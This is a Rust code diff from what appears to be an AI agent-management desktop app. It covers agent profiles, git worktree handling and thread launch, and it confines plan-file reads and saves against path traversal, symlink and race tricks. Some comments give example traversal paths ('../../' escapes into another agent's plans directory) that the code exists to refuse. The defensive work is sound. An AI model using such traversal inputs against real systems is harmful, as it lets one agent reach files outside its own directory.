+        runtime_id,
         binary,
         // An ACP agent is a process, so there is no endpoint to name.
         endpoint: None,
@@ -3511,19 +6191,61 @@ pub async fn agents_add_acp(
         badge: None,
         sensitive: false,
     };
-    config.profiles.retain(|p| p.id != profile.id);
-    config.profiles.push(profile);
-    config
-        .save()
-        .map_err(|e| CommandError::new("save_profiles", e))?;
-    *state.profiles.write() = config;
+    Ok((spec, profile))
+}
 
-    let discovery = state
-        .agents
-        .read()
-        .get(&runtime_id)
-        .ok_or_else(|| CommandError::new("no_adapter", "The agent was not registered."))?;
-    Ok(discovery.discover().await)
+/// The spec Add builds for a saved profile whose id and runtime id are the ones Add mints from
+/// its current name. A profile is all Add saves, so this is what a restart rebuilds an added
+/// agent from. It recognises a shape, not an origin: a hand-written profile of that shape is
+/// taken too, and an added one renamed in the file to a name with another slug is missed.
+pub(crate) fn added_acp_spec(profile: &AgentProfile) -> Option<agent_runtime::AcpAgentSpec> {
+    let (spec, added) =
+        added_acp_agent(&profile.name, &profile.binary, profile.args.clone()).ok()?;
+    (added.id == profile.id && added.runtime_id == profile.runtime_id).then_some(spec)
+}
+
+/// The name of the adapter Tervin itself ships under an id, if it ships one.
+fn built_in_named(runtime_id: &str) -> Option<String> {
+    agent_runtime::RuntimeRegistry::new(None)
+        .get(runtime_id)
+        .map(|runtime| runtime.identity().display_name)
+}
+
+/// Refuse a profile on a built-in ACP adapter's id that runs a program the adapter does not.
+///
+/// The adapter appends its own arguments to whatever the profile runs, so `python3 agent.py`
+/// on `gemini-acp` starts as `python3 agent.py --acp`. Decided by the profile's shape and not
+/// its name, which says nothing about who wrote the file or what they meant. The built-in's
+/// own program, by name or by a path ending in it, launches; so does a profile naming none,
+/// which `ProfileConfig` gives the built-in's own when it reads the profile. Claude Code and
+/// Codex are not ACP specs: a profile pointing them at another install is how two installs are
+/// driven, and is left alone.
+pub(crate) fn refuse_another_program_on_a_built_in(profile: &AgentProfile) -> Result<()> {
+    // As it is: `ProfileConfig` read it trimmed and never blank here, the value every launch spawns.
+    let binary = profile.binary.as_str();
+    let Some(built_in) = agent_runtime::known_acp_agents()
+        .into_iter()
+        .find(|spec| spec.runtime_id == profile.runtime_id)
+    else {
+        return Ok(());
+    };
+    if Path::new(binary).file_name() == Some(built_in.binary.as_ref()) {
+        return Ok(());
+    }
+    Err(CommandError::new(
+        "ambiguous_agent",
+        format!(
+            "Profile `{}` uses Tervin's built-in {} adapter but runs `{binary}`, which that \
+             adapter does not launch, so Tervin starts nothing. If it is an agent of its own, \
+             add it in Settings under its own name and delete this profile from {}; if it is \
+             meant to be {}, set its binary to `{}`.",
+            profile.name,
+            built_in.display_name,
+            tervin_core::paths::abbreviate(&ProfileConfig::path()),
+            built_in.display_name,
+            built_in.binary,
+        ),
+    ))
 }
 
 /// Register a user-configured model endpoint, and write down both records it needs.
@@ -3548,6 +6270,18 @@ pub async fn agents_add_acp(
 #[tauri::command]
 pub async fn agents_add_local_model(
     state: State<'_, Arc<AppState>>,
+    display_name: String,
+    base_url: String,
+    api_key: Option<String>,
+    api_key_env: Option<String>,
+) -> Result<agent_runtime::Discovery> {
+    add_local_model(state.inner(), display_name, base_url, api_key, api_key_env).await
+}
+
+/// `agents_add_local_model`'s body, reachable without a window so a test can hold what a
+/// typed key reaches: the adapter's memory, and no file.
+pub async fn add_local_model(
+    state: &AppState,
     display_name: String,
     base_url: String,
     api_key: Option<String>,
@@ -3709,7 +6443,12 @@ pub fn agents_save_profiles(
 #[serde(tag = "kind", rename_all = "snake_case")]
 pub enum ThreadPlacement {
     /// The Thread has a checkout to itself.
-    Isolated { worktree: ThreadWorktree },
+    /// `tier` is what the Thread was launched in: `Worktree` for the composer, and the
+    /// retained Plan's tier for a Board launch (spec 008, T032). Never a claim of a gate.
+    Isolated {
+        worktree: ThreadWorktree,
+        tier: tervin_core::Isolation,
+    },
     /// The Thread edits the directory it was given, alongside everything else there.
     Shared { path: PathBuf, reason: String },
 }
@@ -3718,14 +6457,14 @@ impl ThreadPlacement {
     /// The directory the agent is actually launched in.
     pub fn cwd(&self) -> &Path {
         match self {
-            Self::Isolated { worktree } => &worktree.cwd,
+            Self::Isolated { worktree, .. } => &worktree.cwd,
             Self::Shared { path, .. } => path,
         }
     }
 
     pub fn worktree(&self) -> Option<&ThreadWorktree> {
         match self {
-            Self::Isolated { worktree } => Some(worktree),
+            Self::Isolated { worktree, .. } => Some(worktree),
             Self::Shared { .. } => None,
         }
     }
@@ -3887,7 +6626,12 @@ pub fn place_thread(
         // [`thread_worktrees`] to report — Tervin passing `--force` on a path it
         // chose, in a branch nobody is watching, is exactly the habit this slice's
         // cleanup policy exists to not have.
-        let _ = git.remove_worktree(&repo, &root, false);
+        let _ = crate::work::remove_thread_worktree(
+            git,
+            &repo,
+            &root,
+            &agent_runtime::isolation::records_dir(),
+        );
         let _ = git.delete_branch(&repo, &branch);
 
         return shared(format!(
@@ -3907,6 +6651,7 @@ pub fn place_thread(
             // only if `worktree list` reported none.
             branch: created.branch.unwrap_or(branch),
         },
+        tier: tervin_core::Isolation::Worktree,
     }
 }
 
@@ -3940,17 +6685,16 @@ pub enum WorktreeOutcome {
         branch: String,
         reason: String,
     },
-    /// Kept whole, because removing it would have destroyed uncommitted work.
+    /// Kept whole, because it has uncommitted work or still belongs to a Task.
     Kept {
         path: String,
         branch: String,
         /// Files git reports as changed there.
         ///
-        /// `None` when git could not be asked a second time. The refusal in `reason`
-        /// has already established that there is something in the worktree; a `0`
-        /// here would say the opposite.
+        /// `None` when git could not be asked. A Task can retain a clean checkout,
+        /// so zero is meaningful when ownership rather than dirt prevented removal.
         uncommitted: Option<usize>,
-        /// git's own words for why it refused.
+        /// Git's refusal or the Task that still owns this checkout.
         reason: String,
     },
 }
@@ -3968,7 +6712,12 @@ pub fn retire_worktree(
     // `false`, always. See [`git_service::GitService::remove_worktree`]: without it
     // git refuses a worktree that "contains modified or untracked files", and that
     // refusal is the policy rather than an obstacle to it.
-    if let Err(e) = git.remove_worktree(&worktree.repo, &worktree.path, false) {
+    if let Err(e) = crate::work::remove_thread_worktree(
+        git,
+        &worktree.repo,
+        &worktree.path,
+        &agent_runtime::isolation::records_dir(),
+    ) {
         // Counted *after* the refusal, never before. What keeps a worktree is git's
         // answer; this is only the sentence that describes it, and a count taken first
         // would be a second opinion competing with the one that decided.
@@ -3996,7 +6745,7 @@ pub fn retire_worktree(
 pub struct KeptWorktree {
     pub path: String,
     pub branch: String,
-    /// True while a Thread is still registered against it.
+    /// True while Tervin holds it for a Thread, running or not, so Review can read it.
     pub in_use: bool,
     /// Files git reports as changed there. `None` when git could not be asked.
     pub uncommitted: Option<usize>,
@@ -4014,7 +6763,8 @@ pub struct KeptWorktree {
 /// comes from Tervin's own record — the `Link::File` on that Thread's most recent
 /// `plan.proposed`, which was written when the host *observed* the agent writing the
 /// file — so a UI that has been tricked into asking for something else has nothing to
-/// ask with. There is no traversal to defend against because there is no path parameter.
+/// ask with. The record is still an agent's string and not a checked place, which is
+/// what [`save_plan_text`] confines.
 ///
 /// The plan file this Thread wrote, read back from disk.
 ///
@@ -4025,7 +6775,9 @@ pub struct KeptWorktree {
 /// correct and the surface was the thing that was wrong.
 ///
 /// A Thread is named, never a path, for [`plan_save`]'s reason: the host takes the path
-/// from that Thread's own `plan.proposed` link, so this cannot be pointed anywhere. In
+/// from that Thread's own `plan.proposed` link, so a caller cannot point this anywhere.
+/// The agent that wrote the record can, so the file is read only where [`plan_save`]
+/// would write it, which [`authorised_plan`] decides for both. In
 /// particular it is *not* [`fs_read_text`], which is confined to the open project — a
 /// runtime's plans directory is under the user's home and outside every project, so the
 /// confined reader refuses it correctly and is the wrong door.
@@ -4041,22 +6793,39 @@ pub async fn plan_read(
 ) -> Result<Option<String>> {
     let store = state.store.clone();
     let id = tervin_core::ThreadId::from(thread_id);
-    blocking(move || plan_file_text(&store, &id)).await
+    let (root, worktree, plans) = plan_roots(&state, &id);
+    blocking(move || plan_file_text(&store, &id, &root, &worktree, &plans)).await
 }
 
-/// The body of [`plan_read`], `pub` and reachable without a webview.
+/// The three kinds of place a Thread's plan may be: the open project, that Thread's own
+/// worktree when this process cut one, and the configured agents' plans directories.
 ///
-/// Extracted for the reason [`follow_project`] is: a `#[tauri::command]` takes a `State`,
-/// a `State` exists only inside a webview call, and a rule about which file a Thread's
-/// plan is in is worth driving from a test rather than reading.
-pub fn plan_file_text(
+/// The Thread's own worktree and not the registry's every entry: another Thread's
+/// checkout is another agent's work, and a plan recorded by this one has no business
+/// in it.
+fn plan_roots(
+    state: &AppState,
+    id: &tervin_core::ThreadId,
+) -> (PathBuf, Vec<PathBuf>, Vec<PathBuf>) {
+    (
+        state.project_root(),
+        state
+            .thread_worktree(id)
+            .map(|w| w.path)
+            .into_iter()
+            .collect(),
+        plans_directories(&state.profiles.read().profiles, dirs::home_dir().as_deref()),
+    )
+}
+
+/// The file a Thread's most recent `plan.proposed` names, as the agent recorded it.
+fn recorded_plan_path(
     store: &block_engine::Store,
     id: &tervin_core::ThreadId,
 ) -> Result<Option<String>> {
-    let events = store.thread_events(id, 5000)?;
-    let Some(path) = events
+    let events = store.thread_events_from_newest(id, "plan.proposed", 1)?;
+    Ok(events
         .iter()
-        .rev()
         .find(|e| {
             matches!(
                 e.payload,
@@ -4068,23 +6837,164 @@ pub fn plan_file_text(
                 tervin_core::events::Link::File { path, .. } => Some(path.clone()),
                 _ => None,
             })
+        }))
+}
+
+/// The file a recorded plan path leads to and the root it was recognised under, or a
+/// refusal when the first is not inside the second.
+///
+/// **A plan belongs to the directory its recorded path names, and to no other.** The
+/// record is what an agent passed its `Write` tool, so `<A's plans>/../../<B's
+/// plans>/victim.md` is a path under A's directory by its prefix and a file in B's by
+/// the filesystem, and a list of allowed places that held both accepted it. So the root
+/// is chosen from the text, by the rule the adapter recognised the plan with
+/// ([`agent_runtime::claude::names_a_file_under`]), the longest root the text names when
+/// several do, and the file is then resolved and must be inside *that* root, resolved
+/// too. No other root is tried when it is not: a project that holds two plans
+/// directories holds a link from one into the other as well. `..` fails the first half;
+/// a link out of the directory fails the second.
+///
+/// The read and the save both come through here, because a file the plan view shows is
+/// a file the next save replaces.
+fn authorised_plan(
+    recorded: &str,
+    project_root: &Path,
+    thread_worktree: &[PathBuf],
+    plans_directories: &[PathBuf],
+) -> Result<(PathBuf, PathBuf)> {
+    use agent_runtime::claude::names_a_file_under;
+
+    let resolved = Path::new(recorded).canonicalize().map_err(|e| {
+        CommandError::new("no_such_path", format!("{recorded} cannot be read: {e}"))
+    })?;
+    // One root, and never a second chance at another: the project can hold a plans
+    // directory, and a link out of that directory still lands inside the project. When
+    // several roots name the path, the longest is the one it was written under.
+    plans_directories
+        .iter()
+        .chain(thread_worktree)
+        .map(PathBuf::as_path)
+        .chain([project_root])
+        .filter(|root| names_a_file_under(&root.to_string_lossy(), recorded))
+        .max_by_key(|root| root.to_string_lossy().trim_end_matches('/').len())
+        .and_then(|root| root.canonicalize().ok())
+        .filter(|root| resolved.starts_with(root))
+        .map(|root| (resolved.clone(), root))
+        .ok_or_else(|| {
+            CommandError::new(
+                "plan_outside_project",
+                format!(
+                    "{recorded} resolves to {}, which is not inside the directory the plan \
+                     was recorded under. Tervin reads and saves a plan only inside the place \
+                     its path names (the open project, this Thread's own worktree or an \
+                     agent's plans directory), so nothing was written.",
+                    resolved.display()
+                ),
+            )
         })
-    else {
+}
+
+/// The body of [`plan_read`], `pub` and reachable without a webview.
+///
+/// Extracted for the reason [`follow_project`] is: a `#[tauri::command]` takes a `State`,
+/// a `State` exists only inside a webview call, and a rule about which file a Thread's
+/// plan is in is worth driving from a test rather than reading.
+pub fn plan_file_text(
+    store: &block_engine::Store,
+    id: &tervin_core::ThreadId,
+    project_root: &Path,
+    thread_worktree: &[PathBuf],
+    plans_directories: &[PathBuf],
+) -> Result<Option<String>> {
+    let Some(path) = recorded_plan_path(store, id)? else {
         return Ok(None);
     };
 
-    let target = PathBuf::from(&path);
     // `symlink_metadata`, as `plan_save` uses: a plan path that has become a symlink to
     // somewhere else is not this Thread's plan, and following it would read a file the
     // link's author chose rather than the one the agent wrote.
-    match std::fs::symlink_metadata(&target) {
-        Ok(meta) if meta.is_file() => Ok(std::fs::read_to_string(&target).ok()),
-        _ => Ok(None),
+    if !std::fs::symlink_metadata(&path).is_ok_and(|meta| meta.is_file()) {
+        return Ok(None);
     }
+    // A record that leads somewhere `plan_save` would refuse to write is the third
+    // absence: the surface falls back to the text the event carries, which is the
+    // agent's own proposal and the contents of no file.
+    let Ok((target, root)) =
+        authorised_plan(&path, project_root, thread_worktree, plans_directories)
+    else {
+        return Ok(None);
+    };
+    Ok(read_inside_after(&target, &|dir| dir.starts_with(&root), || {}).ok())
 }
 
-/// Three further refusals, none of which is the primary one:
+/// Read `target` through its parent directory held open, the reading half of
+/// [`replace_beside`]: the parent is opened refusing a link, the kernel is asked where it
+/// is and `inside` decides on that answer, and the file is then opened relative to the
+/// descriptor, refusing a link and anything that is not a regular file. A name swapped
+/// after the caller's check moves a name and not the directory this holds.
 ///
+/// `interference` runs where another process could act, after every check the caller
+/// made and before the directory is opened.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+fn read_inside_after(
+    target: &Path,
+    inside: &dyn Fn(&Path) -> bool,
+    interference: impl FnOnce(),
+) -> std::io::Result<String> {
+    use std::io::Read;
+    use std::os::fd::{AsRawFd, FromRawFd, OwnedFd};
+    use std::os::unix::ffi::OsStrExt;
+
+    let c_string = |name: &std::ffi::OsStr| {
+        std::ffi::CString::new(name.as_bytes()).map_err(std::io::Error::from)
+    };
+    let parent_c = c_string(target.parent().unwrap_or(Path::new(".")).as_os_str())?;
+    let name_c = c_string(target.file_name().unwrap_or_default())?;
+
+    interference();
+
+    let dir = open_directory(None, &parent_c)?;
+    let real = held_directory_path(&dir)?;
+    if !inside(&real) {
+        return Err(std::io::Error::other(format!(
+            "the directory is now {}",
+            real.display()
+        )));
+    }
+    // `O_NONBLOCK` so a FIFO swapped in for the file is refused below rather than waited
+    // on for a writer that never comes.
+    // SAFETY: `dir` is open and `name_c` is a NUL-terminated string that outlives the call.
+    let fd = retrying(|| unsafe {
+        libc::openat(
+            dir.as_raw_fd(),
+            name_c.as_ptr(),
+            libc::O_RDONLY | libc::O_NOFOLLOW | libc::O_NONBLOCK | libc::O_CLOEXEC,
+        )
+    })?;
+    // SAFETY: `fd` was returned by the `openat` above and nothing else owns it.
+    let mut file = std::fs::File::from(unsafe { OwnedFd::from_raw_fd(fd) });
+    if !file.metadata()?.is_file() {
+        return Err(std::io::Error::other("not a regular file"));
+    }
+    let mut text = String::new();
+    file.read_to_string(&mut text)?;
+    Ok(text)
+}
+
+#[cfg(not(any(target_os = "macos", target_os = "linux")))]
+fn read_inside_after(
+    _target: &Path,
+    _inside: &dyn Fn(&Path) -> bool,
+    _interference: impl FnOnce(),
+) -> std::io::Result<String> {
+    Err(std::io::ErrorKind::Unsupported.into())
+}
+
+/// Four further refusals, none of which is the primary one:
+///
+/// - The file must resolve inside the place its recorded path names: the open project,
+///   this Thread's own worktree or an agent's plans directory. Anywhere else, another
+///   agent's plans directory included, is refused with where it is.
 /// - The Thread must have proposed a plan that named a file. `ExitPlanMode` names none,
 ///   and a Thread with no plan has nothing to save.
 /// - The file must already exist and be a regular file. This updates what the agent
@@ -4101,55 +7011,98 @@ pub async fn plan_save(
     state: State<'_, Arc<AppState>>,
     thread_id: String,
     text: String,
+    expected: String,
 ) -> Result<String> {
     let store = state.store.clone();
     let id = tervin_core::ThreadId::from(thread_id);
+    let (root, worktree, plans) = plan_roots(&state, &id);
     blocking(move || {
-        let events = store.thread_events(&id, 5000)?;
-        let path = events
-            .iter()
-            .rev()
-            .find(|e| {
-                matches!(
-                    e.payload,
-                    tervin_core::events::EventPayload::PlanProposed { .. }
-                )
-            })
-            .and_then(|e| {
-                e.links.iter().find_map(|link| match link {
-                    tervin_core::events::Link::File { path, .. } => Some(path.clone()),
-                    _ => None,
-                })
-            })
-            .ok_or_else(|| {
-                CommandError::new(
-                    "no_plan_file",
-                    "This Thread's plan was not written to a file, so there is nothing to save it \
-                     back to.",
-                )
-            })?;
-
-        let target = PathBuf::from(&path);
-        let meta = std::fs::symlink_metadata(&target)
-            .map_err(|e| CommandError::new("no_such_path", format!("{}: {e}", target.display())))?;
-        if !meta.is_file() {
-            return Err(CommandError::new(
-                "not_a_file",
-                format!("{} is not a regular file.", target.display()),
-            ));
-        }
-
-        // Beside it, so the rename cannot cross a filesystem and fall back to a copy.
-        let temp = target.with_extension("tervin-tmp");
-        std::fs::write(&temp, text.as_bytes())
-            .map_err(|e| CommandError::new("write_failed", format!("{}: {e}", temp.display())))?;
-        std::fs::rename(&temp, &target).map_err(|e| {
-            let _ = std::fs::remove_file(&temp);
-            CommandError::new("write_failed", format!("{}: {e}", target.display()))
-        })?;
-        Ok(path)
+        save_plan_text(
+            &store,
+            &id,
+            &text,
+            Some(&expected),
+            &root,
+            &worktree,
+            &plans,
+        )
     })
     .await
+}
+
+/// Where the configured agents keep the plans they write.
+///
+/// `<config dir>/plans` for every profile that sets a `CLAUDE_CONFIG_DIR`, and
+/// `~/.claude/plans`, which is where a profile that sets none writes. It is the rule the
+/// Claude adapter recognises a plan by, and that adapter is the only producer of a
+/// `plan.proposed` that names a file. Every profile's rather than the Thread's own,
+/// because a Thread does not record which profile launched it; so a plan written under
+/// a profile that has since been removed is refused by [`save_plan_text`], and says where
+/// it is. The list is candidates and not a grant: [`authorised_plan`] takes from it only
+/// a directory the recorded path itself names, and keeps the file inside that one.
+fn plans_directories(profiles: &[AgentProfile], home: Option<&Path>) -> Vec<PathBuf> {
+    profiles
+        .iter()
+        .filter_map(|profile| {
+            profile
+                .resolved_env()
+                .into_iter()
+                .find(|(name, value)| name == "CLAUDE_CONFIG_DIR" && !value.is_empty())
+                .map(|(_, value)| PathBuf::from(value))
+        })
+        .chain(home.map(|home| home.join(".claude")))
+        .map(|config| config.join("plans"))
+        .collect()
+}
+
+/// All of [`plan_save`] but the state lookup, so a test drives real files.
+///
+/// **The path is the Thread's own record and is still confined.** The record is what
+/// an agent passed its `Write` tool, recognised as a plan by its prefix, so
+/// `<plans>/../../elsewhere.md` is a plan by that rule and a file anywhere by the
+/// filesystem's. [`authorised_plan`] resolves it and keeps it inside the one root the
+/// record names, and the write then asks the same of the directory it holds.
+/// `thread_worktree` is the worktree of the Thread named here, or nothing.
+///
+/// `expected` is the plan as the reader's revision started from it, and a file that no
+/// longer holds it, because the agent wrote it again, is refused as `changed_on_disk`
+/// rather than replaced (#246).
+pub fn save_plan_text(
+    store: &block_engine::Store,
+    id: &tervin_core::ThreadId,
+    text: &str,
+    expected: Option<&str>,
+    project_root: &Path,
+    thread_worktree: &[PathBuf],
+    plans_directories: &[PathBuf],
+) -> Result<String> {
+    let path = recorded_plan_path(store, id)?.ok_or_else(|| {
+        CommandError::new(
+            "no_plan_file",
+            "This Thread's plan was not written to a file, so there is nothing to save it \
+             back to.",
+        )
+    })?;
+
+    let recorded = PathBuf::from(&path);
+    let meta = std::fs::symlink_metadata(&recorded)
+        .map_err(|e| CommandError::new("no_such_path", format!("{}: {e}", recorded.display())))?;
+    if !meta.is_file() {
+        return Err(CommandError::new(
+            "not_a_file",
+            format!("{} is not a regular file.", recorded.display()),
+        ));
+    }
+
+    let (target, root) = authorised_plan(&path, project_root, thread_worktree, plans_directories)?;
+    replace_beside(
+        &target,
+        text,
+        None,
+        expected.map(str::as_bytes),
+        &|dir, _| dir.starts_with(&root),
+    )?;
+    Ok(path)
 }
 
 /// Give a Thread a name of your own.
@@ -4213,15 +7166,15 @@ pub fn rename_thread(
         ));
     }
 
-    let Some(mut thread) = store.get_thread(id)? else {
+    // In place, not read and written whole: a whole-row write would put back a launch record
+    // a Stop cleared between the read and the write, and offer the stopped Thread again.
+    if !store.set_thread_title(id, trimmed)? {
         return Err(CommandError::new(
             "no_such_thread",
             "That Thread is not in this workspace's record.",
         ));
-    };
-    trimmed.clone_into(&mut thread.task_title);
-    store.upsert_thread(&thread)?;
-    Ok(thread.task_title)
+    }
+    Ok(trimmed.to_string())
 }
 
 /// Forget one Thread: its row, its events, and everything they reached through.
@@ -4236,9 +7189,24 @@ pub fn rename_thread(
 /// user's files.
 #[tauri::command]
 pub async fn thread_forget(state: State<'_, Arc<AppState>>, thread_id: String) -> Result<usize> {
-    let store = state.store.clone();
+    let state = state.inner().clone();
+    // Ordered against a resume, so a forgotten row is not registered again by one in flight.
+    let lock = state.clone();
+    let _verdict = lock.verdicts.lock().await;
     let id = tervin_core::ThreadId::from(thread_id);
-    blocking(move || Ok(store.forget_thread(&id)?)).await
+    // Through the snapshots, so a packet prepared from this Thread goes with it.
+    blocking(move || {
+        let forgotten = state.handoff_snapshots.forget_thread(&state.store, &id)?;
+        state.launches.forget_packets(&state.store);
+        state.arenas.forget_packets(&state.store);
+        crate::knowledge::forget_transcript(
+            &state.indexing_text,
+            &tervin_core::paths::knowledge_db(),
+            Some(id.as_str()),
+        );
+        Ok(forgotten)
+    })
+    .await
 }
 
 /// Forget every Thread. Returns how many events were removed.
@@ -4246,8 +7214,21 @@ pub async fn thread_forget(state: State<'_, Arc<AppState>>, thread_id: String) -
 /// Blocks survive, for [`thread_forget`]'s reason.
 #[tauri::command]
 pub async fn threads_forget_all(state: State<'_, Arc<AppState>>) -> Result<usize> {
-    let store = state.store.clone();
-    blocking(move || Ok(store.forget_all_threads()?)).await
+    let state = state.inner().clone();
+    let lock = state.clone();
+    let _verdict = lock.verdicts.lock().await;
+    blocking(move || {
+        let forgotten = state.handoff_snapshots.forget_all(&state.store)?;
+        state.launches.forget_packets(&state.store);
+        state.arenas.forget_packets(&state.store);
+        crate::knowledge::forget_transcript(
+            &state.indexing_text,
+            &tervin_core::paths::knowledge_db(),
+            None,
+        );
+        Ok(forgotten)
+    })
+    .await
 }
 
 /// The Threads this project has run, most recently touched first.
@@ -4263,11 +7244,9 @@ pub async fn threads_forget_all(state: State<'_, Arc<AppState>>) -> Result<usize
 /// on a thousand rows. What falls off the end is still in the database and still in
 /// search — this is the Deck's window on it, not the record.
 ///
-/// **Nothing here is a live session.** A Thread holds an agent process that is a child
-/// of the window, so every row this returns names a process that is gone; the caller
-/// marks them accordingly and the composer has no session to send to. That is the same
-/// fact `pane://supervisor-lost` states for a pane, and the reason this returns stored
-/// rows rather than anything resembling a handle.
+/// **Nothing here is a live session.** These are stored rows and never handles. A row
+/// can still name a session this host holds, after a reload of the webview alone, so
+/// the caller asks `thread_info` about each one rather than reading every row as gone.
 #[tauri::command]
 pub async fn threads_recent(
     state: State<'_, Arc<AppState>>,
@@ -4316,14 +7295,126 @@ pub struct RecentThread {
 /// the user made themselves is theirs and is not Tervin's to list as leftovers.
 #[tauri::command]
 pub async fn thread_worktrees(state: State<'_, Arc<AppState>>) -> Result<Vec<KeptWorktree>> {
-    let git = state.git.clone();
-    let root = state.project_root();
-    let registered = state.worktree_roots();
-    blocking(move || kept_worktrees(&git, &root, &registered)).await
+    let state = Arc::clone(&state);
+    blocking(move || held_worktrees(&state)).await
 }
 
-/// All of [`thread_worktrees`] but the state lookup, so a test drives what the command
-/// runs rather than a second copy of it.
+/// All of [`thread_worktrees`], so a test drives it over a restarted `AppState`.
+///
+/// What an earlier Tervin cut is taken back here rather than at startup: each costs a few git
+/// processes a launch would wait for, and the window asks this before it reads any checkout.
+pub fn held_worktrees(state: &AppState) -> Result<Vec<KeptWorktree>> {
+    let root = state.project_root();
+    restore_worktrees(state, &root)?;
+    kept_worktrees(&state.git, &root, &state.worktree_roots())
+}
+
+/// Put the checkouts an earlier Tervin cut for this project back in [`AppState::worktrees`].
+///
+/// This widens [`confined_to_project`], so git's list only says where to look: what admits a
+/// checkout is Tervin's own row naming that exact path, for the Thread its directory is named
+/// after. An agent can add a worktree, and name it as Tervin would, but not that record.
+fn restore_worktrees(state: &AppState, project: &Path) -> Result<()> {
+    let git = &state.git;
+    let Some(repo) = git.repo_root(project) else {
+        return Ok(());
+    };
+    let Ok(cut_into) = tervin_core::paths::worktrees_dir().canonicalize() else {
+        return Ok(());
+    };
+    let Some(within) = relative_within(project, &repo) else {
+        return Ok(());
+    };
+    for listed in git.worktrees(&repo).map_err(CommandError::from)? {
+        let path = PathBuf::from(&listed.path);
+        if listed.is_current || path.parent() != Some(cut_into.as_path()) {
+            continue;
+        }
+        let Some(id) = path.file_name().and_then(|n| n.to_str()) else {
+            continue;
+        };
+        let id = ThreadId::from_external(id);
+        if state.worktrees.read().contains_key(&id) {
+            continue;
+        }
+        let Some((cwd, branch)) =
+            recorded_checkout(state, &id, &listed.path, project, &repo, &within)
+        else {
+            continue;
+        };
+        // Last, because it is the one that costs processes.
+        if !git.is_checkout_of(&path, &repo) {
+            continue;
+        }
+        // A Thread registered meanwhile keeps its own entry.
+        state
+            .worktrees
+            .write()
+            .entry(id.clone())
+            .or_insert_with(|| ThreadWorktree {
+                path: path.clone(),
+                cwd,
+                repo: repo.clone(),
+                branch,
+            });
+        // A removal that ended before the insert found no entry to forget.
+        if !path.is_dir() {
+            state.worktrees.write().remove(&id);
+        }
+    }
+    Ok(())
+}
+
+/// Where in the checkout at `path` its Thread worked, and its branch, if Tervin recorded that
+/// path for the Thread `id` or for the Task of this project that holds it. The Task's row is
+/// read too because deleting agent history deletes the Thread's and leaves the Task in review.
+fn recorded_checkout(
+    state: &AppState,
+    id: &ThreadId,
+    path: &str,
+    project: &Path,
+    repo: &Path,
+    within: &Path,
+) -> Option<(PathBuf, String)> {
+    let place = Path::new(path).join(within);
+    let thread = state.store.get_thread(id).unwrap_or_else(|e| {
+        tracing::warn!("the record of {id} could not be read: {e}");
+        None
+    });
+    if let Some(thread) = thread.filter(|t| t.worktree.as_deref() == Some(path)) {
+        let cwd = PathBuf::from(&thread.cwd);
+        // One started beside the open project in the same repository is another project's.
+        let ours = cwd.starts_with(&place) || place.starts_with(&cwd);
+        // So is one cut from another checkout of it, which git lists here all the same. A row
+        // older than that part of the record is held to the rest.
+        let ours = ours
+            && thread
+                .launch
+                .and_then(|launch| launch.repo)
+                .is_none_or(|from| {
+                    Path::new(&from).canonicalize().ok() == repo.canonicalize().ok()
+                });
+        return thread
+            .git_branch
+            .filter(|_| ours && cwd.starts_with(path))
+            .map(|branch| (cwd, branch));
+    }
+    let tasks = state.work.tasks(&tervin_work::TaskFilter {
+        project_root: Some(crate::work::project_key(project)),
+        include_archived: true,
+        ..Default::default()
+    });
+    let task = tasks
+        .unwrap_or_else(|e| {
+            tracing::warn!("the board could not be read for {id}: {e}");
+            Vec::new()
+        })
+        .into_iter()
+        .find(|t| t.thread_id.as_ref() == Some(id) && t.worktree.as_deref() == Some(path))?;
+    Some((place, task.branch?))
+}
+
+/// The Thread worktrees git lists, each marked with whether it is in `registered`.
 pub fn kept_worktrees(
     git: &git_service::GitService,
     project_root: &Path,
@@ -4428,7 +7519,8 @@ pub struct ThreadStartRequest {
     pub effort: Option<String>,
     pub permission_mode: Option<String>,
     pub task_title: Option<String>,
-    /// Resume a previous session by its runtime-issued id.
+    /// Resume a previous session by its runtime-issued id. One Tervin launched keeps what it
+    /// was launched with, or is refused ([`stored_session`]).
     pub resume_id: Option<String>,
     /// Run in the project's own working tree instead of a worktree of this Thread's.
     ///
@@ -4439,6 +7531,13 @@ pub struct ThreadStartRequest {
     /// costs the guarantee, so it is asked for rather than inherited.
     #[serde(default)]
     pub share_worktree: bool,
+    /// The trigger match that asked for this Thread, as `trigger://fired` numbered it.
+    #[serde(default)]
+    pub trigger_match: Option<usize>,
+    /// Start Claude Code without its tools to edit, run a command or start another agent, as the
+    /// host does for a check of a Task's checkout (spec 026 US3). The window has no say in it.
+    #[serde(skip)]
+    pub read_only: bool,
 }
 
 #[derive(Debug, Serialize)]
@@ -4463,8 +7562,35 @@ pub async fn thread_start(
     app: AppHandle,
     request: ThreadStartRequest,
 ) -> Result<ThreadStartResponse> {
+    let resolved = resolve_launch(
+        &state,
+        request.profile_id.as_deref(),
+        request.model.as_deref(),
+        request.effort.as_deref(),
+    )?;
+    let prompt = Some(request.prompt.clone());
+    launch_thread(state.inner(), &app, resolved, request, prompt, false).await
+}
+
+/// What a launch needs settled before anything is created: the profile, its secrets and an
+/// adapter for its runtime. Refusals here have touched nothing.
+pub struct ResolvedLaunch {
+    pub profile: agent_runtime::profile::AgentProfile,
+    pub runtime: Arc<dyn agent_runtime::runtime::AgentRuntime>,
+}
+
+/// `model` and `effort` are the request's, and are checked as [`launch_thread`] will send them:
+/// a blank model is the profile's own, a blank effort is none. A model or effort the runtime
+/// does not offer is refused here, by the rule the Board's launch reads, rather than reaching
+/// the runtime's argv. The window filters the same way; this is the check that holds.
+pub fn resolve_launch(
+    state: &AppState,
+    profile_id: Option<&str>,
+    model: Option<&str>,
+    effort: Option<&str>,
+) -> Result<ResolvedLaunch> {
     let profile = state
-        .profile(request.profile_id.as_deref())
+        .profile(profile_id)
         .ok_or_else(|| CommandError::new("no_profile", "No agent profile is configured."))?;
 
     // A profile names the secrets it needs and never holds their values. Absent
@@ -4491,6 +7617,7 @@ pub async fn thread_start(
             ),
         ));
     }
+    refuse_another_program_on_a_built_in(&profile)?;
 
     let runtime = state
         .agents
@@ -4506,9 +7633,123 @@ pub async fn thread_start(
             )
         })?;
 
+    let model = model
+        .filter(|m| !m.trim().is_empty())
+        .or(profile.model.as_deref());
+    let effort = effort.filter(|e| !e.trim().is_empty());
+    if let Some(refusal) =
+        runtime
+            .launch_options()
+            .choice_refusal(profile.model.as_deref(), model, effort)
+    {
+        return Err(CommandError::new("launch_unmet", refusal));
+    }
+
+    Ok(ResolvedLaunch { profile, runtime })
+}
+
